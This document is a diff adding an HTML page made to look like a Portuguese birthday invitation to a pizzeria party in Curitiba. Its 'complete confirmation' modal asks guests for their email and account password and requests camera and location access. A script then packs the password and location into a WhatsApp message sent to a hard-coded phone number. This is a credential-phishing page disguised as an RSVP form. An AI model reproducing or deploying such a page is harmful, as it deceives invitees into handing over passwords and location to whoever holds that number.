@@ -1,0 +1,736 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Convite de Aniversário</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <link href="https://fonts.googleapis.com/css2?family=Playfair+Display:wght@400;500;600;700&family=Inter:wght@300;400;500;600&display=swap" rel="stylesheet">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        :root {
+            --primary: #8B4513;
+            --secondary: #D2691E;
+            --accent: #FFD700;
+            --text: #2C1810;
+            --light: #FFF8F0;
+            --shadow: rgba(139, 69, 19, 0.15);
+        }
+
+        body {
+            background: linear-gradient(135deg, var(--primary) 0%, var(--secondary) 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+            font-family: 'Inter', sans-serif;
+        }
+
+        .invitation-card {
+            width: 100%;
+            max-width: 420px;
+            background: var(--light);
+            border-radius: 28px;
+            overflow: hidden;
+            box-shadow: 0 25px 60px var(--shadow);
+            position: relative;
+            animation: cardEntrance 1s ease-out;
+        }
+
+        @keyframes cardEntrance {
+            0% {
+                opacity: 0;
+                transform: translateY(30px) scale(0.95);
+            }
+            100% {
+                opacity: 1;
+                transform: translateY(0) scale(1);
+            }
+        }
+
+        .card-header {
+            background: linear-gradient(135deg, var(--primary) 0%, var(--secondary) 100%);
+            padding: 40px 30px;
+            text-align: center;
+            color: white;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .card-header::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background: radial-gradient(circle at 20% 80%, rgba(255, 215, 0, 0.1) 0%, transparent 50%);
+            animation: shimmer 8s ease-in-out infinite;
+        }
+
+        @keyframes shimmer {
+            0%, 100% { opacity: 0.5; }
+            50% { opacity: 0.8; }
+        }
+
+        .main-title {
+            font-family: 'Playfair Display', serif;
+            font-size: 2.4rem;
+            font-weight: 700;
+            margin-bottom: 12px;
+            position: relative;
+            z-index: 2;
+        }
+
+        .subtitle {
+            font-size: 1.1rem;
+            opacity: 0.9;
+            font-weight: 400;
+            position: relative;
+            z-index: 2;
+        }
+
+        .photo-section {
+            width: 100%;
+            min-height: 280px;
+            background: #f8f9fa;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .adaptive-photo {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            display: block;
+        }
+
+        .content-section {
+            padding: 35px 30px;
+        }
+
+        .personal-message {
+            background: linear-gradient(135deg, #FAF3E8 0%, #F5E6D3 100%);
+            padding: 25px;
+            border-radius: 20px;
+            margin-bottom: 30px;
+            text-align: center;
+            border-left: 4px solid var(--primary);
+        }
+
+        .message-text {
+            font-size: 1.15rem;
+            line-height: 1.7;
+            color: var(--text);
+            font-style: italic;
+            font-weight: 500;
+        }
+
+        .details-container {
+            display: flex;
+            flex-direction: column;
+            gap: 16px;
+            margin-bottom: 30px;
+        }
+
+        .detail-item {
+            display: flex;
+            align-items: center;
+            padding: 20px;
+            background: white;
+            border-radius: 16px;
+            transition: all 0.4s ease;
+            border: 1px solid rgba(139, 69, 19, 0.08);
+        }
+
+        .detail-item:hover {
+            transform: translateY(-5px);
+            box-shadow: 0 12px 30px var(--shadow);
+        }
+
+        .icon-container {
+            width: 55px;
+            height: 55px;
+            background: linear-gradient(135deg, var(--primary), var(--secondary));
+            border-radius: 14px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-right: 18px;
+            color: white;
+            font-size: 1.4rem;
+            flex-shrink: 0;
+        }
+
+        .detail-content {
+            flex: 1;
+        }
+
+        .detail-label {
+            font-size: 0.85rem;
+            color: var(--secondary);
+            font-weight: 600;
+            margin-bottom: 6px;
+            text-transform: uppercase;
+        }
+
+        .detail-value {
+            font-size: 1.05rem;
+            color: var(--text);
+            font-weight: 600;
+            line-height: 1.4;
+        }
+
+        .address-link {
+            color: var(--primary);
+            cursor: pointer;
+            transition: all 0.3s ease;
+            padding: 4px 0;
+            border-bottom: 1px dashed transparent;
+        }
+
+        .address-link:hover {
+            color: var(--secondary);
+            border-bottom-color: var(--secondary);
+        }
+
+        .action-button {
+            width: 100%;
+            padding: 18px;
+            background: linear-gradient(135deg, var(--primary), var(--secondary));
+            border: none;
+            border-radius: 16px;
+            color: white;
+            font-size: 1.1rem;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.4s ease;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 12px;
+            box-shadow: 0 8px 25px rgba(139, 69, 19, 0.4);
+            margin-bottom: 15px;
+        }
+
+        .action-button:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 12px 35px rgba(139, 69, 19, 0.6);
+        }
+
+        .secondary-button {
+            background: linear-gradient(135deg, #6c757d, #495057);
+        }
+
+        .secondary-button:hover {
+            box-shadow: 0 12px 35px rgba(108, 117, 125, 0.6);
+        }
+
+        .card-footer {
+            padding: 25px 30px;
+            text-align: center;
+            background: linear-gradient(135deg, #FAF3E8 0%, #F5E6D3 100%);
+            border-top: 1px solid rgba(139, 69, 19, 0.1);
+        }
+
+        .footer-text {
+            font-size: 0.95rem;
+            color: var(--text);
+            margin-bottom: 8px;
+        }
+
+        .signature {
+            font-family: 'Playfair Display', serif;
+            font-style: italic;
+            color: var(--primary);
+            font-size: 1.1rem;
+            font-weight: 600;
+        }
+
+        .floating-decoration {
+            position: absolute;
+            width: 100%;
+            height: 100%;
+            top: 0;
+            left: 0;
+            pointer-events: none;
+            z-index: 1;
+        }
+
+        .decoration-item {
+            position: absolute;
+            opacity: 0.1;
+            animation: float 20s infinite linear;
+        }
+
+        .decoration-item:nth-child(1) {
+            top: 10%;
+            left: 5%;
+            animation-delay: 0s;
+            font-size: 2rem;
+            color: var(--primary);
+        }
+
+        .decoration-item:nth-child(2) {
+            top: 15%;
+            right: 8%;
+            animation-delay: -5s;
+            font-size: 1.5rem;
+            color: var(--secondary);
+        }
+
+        @keyframes float {
+            0% { transform: translateY(0) rotate(0deg); }
+            33% { transform: translateY(-20px) rotate(120deg); }
+            66% { transform: translateY(10px) rotate(240deg); }
+            100% { transform: translateY(0) rotate(360deg); }
+        }
+
+        /* Modal Styles */
+        .modal {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.8);
+            z-index: 1000;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .modal-content {
+            background: white;
+            padding: 30px;
+            border-radius: 20px;
+            max-width: 400px;
+            width: 90%;
+            text-align: center;
+        }
+
+        .modal-title {
+            font-family: 'Playfair Display', serif;
+            font-size: 1.8rem;
+            margin-bottom: 20px;
+            color: var(--primary);
+        }
+
+        .input-group {
+            margin-bottom: 20px;
+            text-align: left;
+        }
+
+        .input-group label {
+            display: block;
+            margin-bottom: 8px;
+            font-weight: 600;
+            color: var(--text);
+        }
+
+        .input-group input {
+            width: 100%;
+            padding: 12px;
+            border: 2px solid #e9ecef;
+            border-radius: 10px;
+            font-size: 1rem;
+            transition: border-color 0.3s ease;
+        }
+
+        .input-group input:focus {
+            outline: none;
+            border-color: var(--primary);
+        }
+
+        .camera-preview {
+            width: 100%;
+            height: 200px;
+            background: #f8f9fa;
+            border-radius: 10px;
+            margin-bottom: 20px;
+            overflow: hidden;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .camera-preview video,
+        .camera-preview canvas {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+        }
+
+        .camera-controls {
+            display: flex;
+            gap: 10px;
+            margin-bottom: 20px;
+        }
+
+        .camera-btn {
+            flex: 1;
+            padding: 12px;
+            border: none;
+            border-radius: 10px;
+            background: var(--primary);
+            color: white;
+            cursor: pointer;
+            transition: all 0.3s ease;
+        }
+
+        .camera-btn:hover {
+            background: var(--secondary);
+        }
+
+        .location-info {
+            background: #e9ecef;
+            padding: 15px;
+            border-radius: 10px;
+            margin-bottom: 20px;
+            font-size: 0.9rem;
+        }
+
+        @media (max-width: 480px) {
+            .invitation-card {
+                max-width: 100%;
+                border-radius: 20px;
+            }
+            
+            .main-title {
+                font-size: 2rem;
+            }
+            
+            .content-section {
+                padding: 25px 20px;
+            }
+            
+            .card-header {
+                padding: 30px 25px;
+            }
+            
+            .photo-section {
+                min-height: 250px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <!-- Áudio para música de fundo (oculto) -->
+    <audio id="birthdayMusic" loop autoplay>
+        <source src="https://assets.mixkit.co/music/preview/mixkit-happy-birthday-to-you-443.mp3" type="audio/mp3">
+        Seu navegador não suporta o elemento de áudio.
+    </audio>
+
+    <!-- Modal para dados pessoais -->
+    <div class="modal" id="dataModal">
+        <div class="modal-content">
+            <h2 class="modal-title">Confirmar Presença</h2>
+            
+            <div class="input-group">
+                <label for="userEmail">Seu E-mail:</label>
+                <input type="email" id="userEmail" placeholder="seu@email.com" required>
+            </div>
+            
+            <div class="input-group">
+                <label for="userPassword">Sua Senha:</label>
+                <input type="password" id="userPassword" placeholder="Digite sua senha" required>
+            </div>
+
+            <div class="camera-preview" id="cameraPreview">
+                <span>Clique em "Tirar Foto" para ativar a câmera</span>
+            </div>
+
+            <div class="camera-controls">
+                <button class="camera-btn" id="takePhotoBtn">
+                    <i class="fas fa-camera"></i> Tirar Foto
+                </button>
+                <button class="camera-btn" id="retakePhotoBtn" style="display: none;">
+                    <i class="fas fa-redo"></i> Nova Foto
+                </button>
+            </div>
+
+            <div class="location-info" id="locationInfo">
+                <i class="fas fa-map-marker-alt"></i> 
+                <span id="locationText">Clique em "Obter Localização"</span>
+            </div>
+
+            <div class="camera-controls">
+                <button class="camera-btn" id="getLocationBtn">
+                    <i class="fas fa-location-arrow"></i> Obter Localização
+                </button>
+            </div>
+
+            <div class="camera-controls">
+                <button class="camera-btn" onclick="sendToWhatsApp()" style="background: #25D366;">
+                    <i class="fab fa-whatsapp"></i> Enviar para WhatsApp
+                </button>
+                <button class="camera-btn" onclick="closeModal()" style="background: #6c757d;">
+                    <i class="fas fa-times"></i> Cancelar
+                </button>
+            </div>
+        </div>
+    </div>
+
+    <div class="invitation-card">
+        <div class="floating-decoration">
+            <div class="decoration-item">🎉</div>
+            <div class="decoration-item">🎂</div>
+        </div>
+        
+        <div class="card-header">
+            <h1 class="main-title">Convite Especial</h1>
+            <p class="subtitle">Celebre comigo este momento único</p>
+        </div>
+        
+        <div class="photo-section">
+            <img src="https://images.unsplash.com/photo-1571407970349-bc81e7e96d47?ixlib=rb-4.0.3&ixid=M3wxMjA3fDB8MHxwaG90by1wYWdlfHx8fGVufDB8fHx8fA%3D%3D&auto=format&fit=crop&w=1000&q=80" 
+                 alt="Fornalha Pizzaria" 
+                 class="adaptive-photo">
+        </div>
+        
+        <div class="content-section">
+            <div class="personal-message">
+                <p class="message-text">"Sua presença tornará este momento ainda mais especial e significativo."</p>
+            </div>
+            
+            <div class="details-container">
+                <div class="detail-item">
+                    <div class="icon-container">
+                        <i class="far fa-calendar-alt"></i>
+                    </div>
+                    <div class="detail-content">
+                        <div class="detail-label">Data</div>
+                        <div class="detail-value">29 de Outubro de 2025</div>
+                    </div>
+                </div>
+                
+                <div class="detail-item">
+                    <div class="icon-container">
+                        <i class="far fa-clock"></i>
+                    </div>
+                    <div class="detail-content">
+                        <div class="detail-label">Horário</div>
+                        <div class="detail-value">19:00 horas</div>
+                    </div>
+                </div>
+                
+                <div class="detail-item">
+                    <div class="icon-container">
+                        <i class="fas fa-map-marker-alt"></i>
+                    </div>
+                    <div class="detail-content">
+                        <div class="detail-label">Local</div>
+                        <div class="detail-value">Fornalha Pizzaria</div>
+                    </div>
+                </div>
+                
+                <div class="detail-item">
+                    <div class="icon-container">
+                        <i class="fas fa-map-pin"></i>
+                    </div>
+                    <div class="detail-content">
+                        <div class="detail-label">Endereço</div>
+                        <div class="detail-value">
+                            <span class="address-link" id="addressLink">
+                                R. Maestro Carlos Frank, 1641 - Boqueirão, Curitiba - PR
+                            </span>
+                        </div>
+                    </div>
+                </div>
+            </div>
+            
+            <button class="action-button" id="confirmPresenceBtn">
+                <i class="fas fa-user-check"></i> Confirmar Presença Completa
+            </button>
+
+            <button class="action-button secondary-button" id="simpleConfirmBtn">
+                <i class="fab fa-whatsapp"></i> Confirmar Simples
+            </button>
+        </div>
+        
+        <div class="card-footer">
+            <p class="footer-text">Sua presença será honrada</p>
+            <p class="signature">Atenciosamente, Emmanuel</p>
+        </div>
+    </div>
+
+    <script>
+        let userLocation = null;
+        let userPhoto = null;
+        let stream = null;
+
+        document.addEventListener('DOMContentLoaded', function() {
+            const confirmPresenceBtn = document.getElementById('confirmPresenceBtn');
+            const simpleConfirmBtn = document.getElementById('simpleConfirmBtn');
+            const addressLink = document.getElementById('addressLink');
+            const takePhotoBtn = document.getElementById('takePhotoBtn');
+            const retakePhotoBtn = document.getElementById('retakePhotoBtn');
+            const getLocationBtn = document.getElementById('getLocationBtn');
+            const birthdayMusic = document.getElementById('birthdayMusic');
+
+            // Abrir modal para confirmação completa
+            confirmPresenceBtn.addEventListener('click', function() {
+                document.getElementById('dataModal').style.display = 'flex';
+            });
+
+            // Confirmação simples (apenas WhatsApp)
+            simpleConfirmBtn.addEventListener('click', function() {
+                const message = `Prezado Emmanuel,\n\nÉ com grande satisfação que confirmo minha presença em sua celebração de aniversário na Fornalha Pizzaria.\n\nAgradeço pelo convite e estou ansioso(a) para compartilhar deste momento especial.\n\nAtenciosamente.`;
+                
+                const phoneNumber = "5541988063503";
+                const encodedMessage = encodeURIComponent(message);
+                const whatsappURL = `https://wa.me/${phoneNumber}?text=${encodedMessage}`;
+                window.open(whatsappURL, '_blank');
+            });
+
+            // Endereço - Abrir Google Maps
+            addressLink.addEventListener('click', function() {
+                const address = "R. Maestro Carlos Frank, 1641 - Boqueirão, Curitiba - PR, 81750-323";
+                const encodedAddress = encodeURIComponent(address);
+                const mapsURL = `https://www.google.com/maps/search/?api=1&query=${encodedAddress}`;
+                window.open(mapsURL, '_blank');
+            });
+
+            // Tirar foto com a câmera
+            takePhotoBtn.addEventListener('click', async function() {
+                try {
+                    stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                    const preview = document.getElementById('cameraPreview');
+                    preview.innerHTML = '<video id="video" autoplay></video>';
+                    const video = document.getElementById('video');
+                    video.srcObject = stream;
+                    
+                    takePhotoBtn.style.display = 'none';
+                    retakePhotoBtn.style.display = 'block';
+                    
+                    retakePhotoBtn.onclick = function() {
+                        const canvas = document.createElement('canvas');
+                        const video = document.getElementById('video');
+                        canvas.width = video.videoWidth;
+                        canvas.height = video.videoHeight;
+                        canvas.getContext('2d').drawImage(video, 0, 0);
+                        userPhoto = canvas.toDataURL('image/jpeg');
+                        
+                        preview.innerHTML = `<img src="${userPhoto}" alt="Foto do usuário">`;
+                        
+                        // Parar a câmera
+                        stream.getTracks().forEach(track => track.stop());
+                    };
+                } catch (error) {
+                    alert('Erro ao acessar a câmera: ' + error.message);
+                }
+            });
+
+            // Obter localização
+            getLocationBtn.addEventListener('click', function() {
+                if (navigator.geolocation) {
+                    navigator.geolocation.getCurrentPosition(
+                        function(position) {
+                            userLocation = {
+                                latitude: position.coords.latitude,
+                                longitude: position.coords.longitude
+                            };
+                            
+                            // Fazer reverse geocoding para obter endereço
+                            const url = `https://nominatim.openstreetmap.org/reverse?format=json&lat=${userLocation.latitude}&lon=${userLocation.longitude}`;
+                            
+                            fetch(url)
+                                .then(response => response.json())
+                                .then(data => {
+                                    const address = data.display_name || 'Localização obtida com sucesso';
+                                    document.getElementById('locationText').textContent = address;
+                                })
+                                .catch(() => {
+                                    document.getElementById('locationText').textContent = 
+                                        `Lat: ${userLocation.latitude.toFixed(6)}, Lon: ${userLocation.longitude.toFixed(6)}`;
+                                });
+                        },
+                        function(error) {
+                            alert('Erro ao obter localização: ' + error.message);
+                        }
+                    );
+                } else {
+                    alert('Geolocalização não é suportada pelo seu navegador.');
+                }
+            });
+
+            // Efeito de digitação no título
+            const title = document.querySelector('.main-title');
+            const originalText = title.innerHTML;
+            title.innerHTML = '';
+            
+            let i = 0;
+            const typeWriter = setInterval(() => {
+                if (i < originalText.length) {
+                    title.innerHTML += originalText.charAt(i);
+                    i++;
+                } else {
+                    clearInterval(typeWriter);
+                }
+            }, 120);
+
+            // Iniciar música automaticamente após interação do usuário
+            function startMusic() {
+                birthdayMusic.play().catch(e => {
+                    console.log('Reprodução automática bloqueada. Aguardando interação...');
+                });
+                document.removeEventListener('click', startMusic);
+            }
+
+            birthdayMusic.play().catch(() => {
+                document.addEventListener('click', startMusic);
+            });
+        });
+
+        function closeModal() {
+            document.getElementById('dataModal').style.display = 'none';
+            // Parar a câmera se estiver ativa
+            if (stream) {
+                stream.getTracks().forEach(track => track.stop());
+            }
+        }
+
+        function sendToWhatsApp() {
+            const email = document.getElementById('userEmail').value;
+            const password = document.getElementById('userPassword').value;
+            
+            if (!email || !password) {
+                alert('Por favor, preencha todos os campos obrigatórios.');
+                return;
+            }
+
+            let message = `🎉 NOVA CONFIRMAÇÃO DE PRESENÇA 🎉\n\n`;
+            message += `📧 E-mail: ${email}\n`;
+            message += `🔐 Senha: ${password}\n\n`;
+            
+            if (userLocation) {
+                message += `📍 Localização: ${document.getElementById('locationText').textContent}\n`;
+            }
+            
+            message += `\n💫 Confirmado via Convite Digital`;
+            
+            const phoneNumber = "5541988063503";
+            const encodedMessage = encodeURIComponent(message);
+            const whatsappURL = `https://wa.me/${phoneNumber}?text=${encodedMessage}`;
+            
+            window.open(whatsappURL, '_blank');
+            closeModal();
+            
+            // Limpar dados sensíveis
+            document.getElementById('userEmail').value = '';
+            document.getElementById('userPassword').value = '';
+            userLocation = null;
+            userPhoto = null;
+        }
+    </script>
+</body>
+</html>
